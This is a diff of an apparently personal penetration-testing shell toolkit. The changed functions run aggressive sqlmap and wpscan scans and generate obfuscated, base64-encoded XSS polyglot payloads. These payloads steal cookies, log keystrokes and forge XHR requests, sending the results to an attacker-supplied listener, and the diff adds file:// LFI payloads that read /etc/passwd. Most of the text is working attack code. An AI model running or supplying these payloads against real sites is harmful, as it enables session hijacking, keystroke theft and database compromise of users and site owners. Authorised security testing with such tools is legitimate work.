@@ -7,6 +7,9 @@ techscan(){
         echo -e "\n[+] HTTPX FINGERPRINTING\n"
         echo $1 | httpx -sc -cl -ct -fr -efqdn -ip -td -cpe -title -pipeline -http2 -ws -vhost -asn -location -server -cdn -cname -tls-grab -silent -json | jq
 
+        echo -e "\n[+] GET REQUEST\n"
+        curl -kisSL -D - $1 -o /dev/null
+
         echo -e "\n[+] HEAD REQUEST\n"
         curl -kisLX HEAD $1
 
@@ -231,47 +234,52 @@ paramscan(){
 
 # Wordpress Scanner
 wordscan(){
-    wpscan --api-token $wp_scan_api --url $1 --enumerate u,vp,vt,cb,dbe --rua --disable-tls-checks --no-banner -t 20
+    wpscan --update
+    wpscan --api-token $wp_scan_api --url $1 --enumerate u,vp,vt,tt,cb,dbe --throttle 500 --plugins-detection aggressive --plugins-version-detection aggressive --detection-mode aggressive --force --random-user-agent --rua --disable-tls-checks --no-banner 
 }
 
-# SQL Injection Scanner
 sqlscan(){
-    echo -e "\nSCANNING REQUEST \"$1\" FOR SQL INJECTION WITH ALL METHODS\n"
-    echo -e "----------------------------------"
-    cat "$1"
-    echo -e "----------------------------------"
-    echo -n "Do you want to append '--smart' to sqlmap to test only if heuristics are positive? (y/n): "
-    read choice
-    case "$choice" in
-        y|Y|yes|YES)
-            sqlmap -r "$1" --level 5 --risk 3 --dbs --smart --privileges --threads=10 --technique=BESQUT --random-agent --batch --fingerprint --parse-errors --banner --flush-session --fresh-queries --tamper=between,space2comment
-            ;;
-        *)
-            sqlmap -r "$1" --level 5 --risk 3 --dbs --privileges --threads=10 --technique=BESQUT --random-agent --batch --fingerprint --parse-errors --banner --flush-session --fresh-queries --tamper=between,space2comment,equaltolike
-            ;;
-    esac
+    read -r param\?"[+] INPUT PARAMETER NAME TO TEST (BLANK FOR ALL / USE * MARKERS INSIDE REQUEST): "
+    read -r technique\?"[+] INPUT INJECTION TECHNIQUES TO TRY (BESQUT): "
+    if [[ -z $param ]]; then
+        echo -e "----------------------------------"
+        cat $1
+        echo -e "----------------------------------"
+        echo -e "sqlmap -r $1 --level 5 --risk 3 --batch --random-agent --threads 10 --dbs --banner --fingerprint --current-user --is-dba --privileges --roles --no-cast --no-escape --technique=$technique --flush-session --fresh-queries --answers='optimize=Y'"
+        echo -e "----------------------------------"
+        sqlmap -r $1 --level 5 --risk 3 --batch --random-agent --threads 10 --dbs --tamper=charencode,equaltolike,space2*,between,if2case,hex2char --banner --fingerprint --current-user --is-dba --privileges --roles --no-cast --no-escape --technique=$technique --flush-session --fresh-queries --answers='optimize=Y'
+    else
+        echo -e "----------------------------------"
+        cat $1
+        echo -e "----------------------------------"
+        echo "sqlmap -r $1 --level 5 --risk 3 --batch --random-agent --threads 10 --dbs --banner --current-user --is-dba --privileges --roles --fingerprint --no-cast --no-escape -p $param --technique=$technique --flush-session --fresh-queries --answers='optimize=Y'"
+        echo -e "---------------------------------"
+        sqlmap -r $1 --level 5 --risk 3 --batch --random-agent --threads 10 --dbs --banner --fingerprint --current-user --is-dba --privileges --roles --no-cast --no-escape -p $param --technique=$technique --flush-session --fresh-queries --answers='optimize=Y'
+    fi
 }
 
 # XSS Exploit generator using obfuscated polyglot
 xssgen() {
-    chnic
-    read -r lport\?"[+] INPUT HTTP PORT: "
+    read -r collab_dom\?"[+] INPUT \"[IP]:[PORT]\" LISTENER STRING: "
+    read -r lfi\?"[+] INPUT FILE PATH TO READ VIA LFI: "
 
-    echo -e "\n[+] COOKIE STEALING\n"
-    b64_cookie=$(echo "fetch('http://$ip:$lport/?cookie='+btoa(document.cookie));" | base64 -w0)
-    echo "jaVasCript:/*-/*\`/*\\\\\`/*'/*\"/**/(/**/OnFOCus=\\\\u0065val(atob('$b64_cookie')) AuTOFOcus TabINDEx=1)//%0D%0A%0D0A//</stYle/</titLe/</teXtarEa/</scRipt/--\!>\\\\x3cA/<A/oNFoCUs=\\\\u0065val(atob('$b64_cookie')) AuTOFocus TaBIndeX=1//>\\\\x3e"
-    echo -e "\n[+] SIMPLE PAYLOADS (Cookie Stealing):\n"
-    echo "<img/src=x/onerror=eval(atob('$b64_cookie'))>"
-    echo "<script/src=\"data:;base64,$b64_cookie\"></script>"
-    echo "<svg/onload=eval(atob(\"$b64_cookie\"));>"
+    echo -e "\n[+] COOKIE STEALING / CALLBACK PoC\n"
+    b64_cookie=$(echo "fetch('http://$collab_dom/foo?cookie='+btoa(document.cookie));" | base64 -w0)
+    echo "jaVasCript:/*-/*\`/*\\\\\`/*'/*\"/**/(/**/OnFOCus=\\\\u0065val(atob('$b64_cookie')) AuTOFOcus TabINDEx=1)//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--\!>\\\\x3cA/<A/oNFoCUs=\\\\u0065val(atob('$b64_cookie')) AuTOFocus TaBIndeX=1//>\\\\x3e" | tee ~/WORDLISTS/bxss_payload.txt
+
     echo -e "\n[+] KEY LOGGING\n"
-    b64_key=$(echo "document.onkeypress=e=>fetch('http://$ip:$lport/?keystroke='+e.key)" | base64 -w0)
-    echo "jaVasCript:/*-/*\`/*\\\\\`/*'/*\"/**/(/**/OnFOCus=\\\\u0065val(atob('$b64_key')) AuTOFOcus TabINDEx=1)//%0D%0A%0D0A//</stYle/</titLe/</teXtarEa/</scRipt/--\!>\\\\x3cA/<A/oNFoCUs=\\\\u0065val(atob('$b64_key')) AuTOFocus TaBIndeX=1//>\\\\x3e"
+    b64_key=$(echo "document.onkeypress=e=>fetch('http://$collab_dom/foo?keystroke='+e.key)" | base64 -w0)
+    echo "jaVasCript:/*-/*\`/*\\\\\`/*'/*\"/**/(/**/OnFOCus=\\\\u0065val(atob('$b64_key')) AuTOFOcus TabINDEx=1)//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--\!>\\\\x3cA/<A/oNFoCUs=\\\\u0065val(atob('$b64_key')) AuTOFocus TaBIndeX=1//>\\\\x3e"
+
+    echo -e "\n[+] REFLECTED LFI / SSRF\n"
+    echo "1) '\"><script>var x=new XMLHttpRequest();x.onreadystatechange=function(){if(x.readyState==4)document.write(x.responseText)};x.open(\"GET\",\"file://$lfi\",false);x.send(null);</script>"
+    echo -e "\n"
+    echo "2) <iframe src='file:///etc/passwd' width='1000' height='1000'></iframe>"
 
     echo ""
-    read -r req\?"[+] INPUT REQUEST FILE TO HIJACK VIA XHR (blank to skip): "
-    read -r cross\?"[+] IS THE REQUEST CROSS-DOMAIN? (Y/N): "
+    read -r req\?"[+] XHR FORGERY (Input raw request file to hijack - Blank to skip): "
     if [[ -f $req ]]; then
+        read -r cross\?"[+] IS THE REQUEST CROSS-DOMAIN? (Y/N): "
         method=$(head -n 1 $req | awk '{print $1}')
         pth=$(head -n 1 $req | awk '{print $2}')
         host=$(grep ^Host $req | awk '{print $2}')
@@ -280,32 +288,23 @@ xssgen() {
         xhr_url="http://${host}${pth}"
 
         cross=""
-        csrf=""
         if [[ $cross =~ [yY] ]]; then
             cross="x.withCredentials = true;"
-            read -r csrf_url\?"[+] INPUT URL TO STEAL CSRF TOKEN (blank if none): "
-            if [[ ! -z $csrf_url ]]; then
-                read -r csrf_name\?"[+] INPUT NAME OF CSRF TOKEN: "
-                csrf="x.open('GET','$csrf_url',false);x.send(null);regx = /${csrf_name}\" value=\"(.*)\"/g;token = regx.exec(x.responseText)[1];"
-            fi
         fi
 
         if [[ $method == "GET" ]]; then
-            b64_key=$(echo "var x=new XMLHttpRequest();${cross}x.onreadystatechange=function(){if(x.readyState==4)fetch(\"http://$ip:$port/?response\"+btoa(x.responseText))};x.open(\"$method\",\"$xhr_url\",false);x.send(null);")
+            b64_key=$(echo "var x=new XMLHttpRequest();${cross}x.onreadystatechange=function(){if(x.readyState==4)fetch(\"http://$collab_dom/foo?response\"+btoa(x.responseText))};x.open(\"$method\",\"$xhr_url\",false);x.send(null);")
         fi
         if [[ $method == "POST" ]]; then
-            b64_key=$(echo "var x=new XMLHttpRequest();${cross}x.onreadystatechange=function(){if(x.readyState==4)fetch(\"http://$ip:$port/?response\"+btoa(x.responseText))};x.open(\"$method\",\"$xhr_url\",false);x.setRequestHeader('Content-type','$content_type');x.send('$post_data');")
+            b64_key=$(echo "var x=new XMLHttpRequest();${cross}x.onreadystatechange=function(){if(x.readyState==4)fetch(\"http://$collab_dom/foo?response\"+btoa(x.responseText))};x.open(\"$method\",\"$xhr_url\",false);x.setRequestHeader('Content-type','$content_type');x.send('$post_data');")
         fi
         echo -e "----------------------------------"
         echo -e "$b64_key"
         echo -e "----------------------------------"
         echo -e "\n[+] XHR FORGERY\n"
         b64_xhr=$(echo $b64_key | base64 -w0)
-        echo -e "jaVasCript:/*-/*\`/*\\\\\`/*'/*\"/**/(/**/OnFOCus=\\\\u0065val(atob('$b64_xhr')) AuTOFOcus TabINDEx=1)//%0D%0A%0D0A//</stYle/</titLe/</teXtarEa/</scRipt/--\!>\\\\x3cA/<A/oNFoCUs=\\\\u0065val(atob('$b64_xhr')) AuTOFocus TaBIndeX=1//>\\\\x3e"
+        echo -e "jaVasCript:/*-/*\`/*\\\\\`/*'/*\"/**/(/**/OnFOCus=\\\\u0065val(atob('$b64_xhr')) AuTOFOcus TabINDEx=1)//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--\!>\\\\x3cA/<A/oNFoCUs=\\\\u0065val(atob('$b64_xhr')) AuTOFocus TaBIndeX=1//>\\\\x3e"
     fi
-
-    echo -e "\n[+] OPENING HTTP SERVER ON \"http://$ip:$lport\"\n"
-    python3 -m http.server $lport >/dev/null
 }
 
 # OS Injection Linux Fuzzer
